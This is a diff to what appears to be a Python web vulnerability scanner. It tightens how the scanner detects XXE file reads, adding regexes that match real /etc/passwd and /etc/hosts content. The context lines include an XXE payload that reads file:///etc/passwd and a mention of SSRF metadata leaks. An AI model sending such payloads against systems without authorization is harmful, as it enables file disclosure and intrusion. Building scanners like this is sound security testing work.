@@ -484,6 +484,9 @@ def test_sqli(url: str, session: requests.Session, params: List[Dict]):
 # XXE
 # ─────────────────────────────────────────────────────────
 
+PASSWD_RE = re.compile(r"^[A-Za-z_][A-Za-z0-9_-]*:[^:]*:\d+:\d+:", re.M)
+HOSTS_RE = re.compile(r"^\s*127\.0\.0\.1\s+localhost\b", re.M)
+
 XXE_PAYLOADS = [
     # Classic read /etc/passwd
     ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'
@@ -538,12 +541,12 @@ def test_xxe(url: str, session: requests.Session, oob=None):
                                  verify=False, timeout=10)
                 body = r.text
 
-                # Check for /etc/passwd content
-                if "root:" in body or "nobody:" in body or "/bin/bash" in body:
+                # Check for the actual /etc/passwd shape, not a bare "root:".
+                if PASSWD_RE.search(body) or "root:x:0:0:" in body:
                     finding("CRITICAL", f"XXE LFI ({label}): /etc/passwd read",
                             url, payload[:100], body[:300])
-                # Check for /etc/hosts content
-                elif "localhost" in body and "127.0.0.1" in body:
+                # Check for the /etc/hosts line shape.
+                elif HOSTS_RE.search(body):
                     finding("HIGH", f"XXE LFI ({label}): /etc/hosts read",
                             url, payload[:100], body[:200])
                 # Metadata leak via XXE SSRF
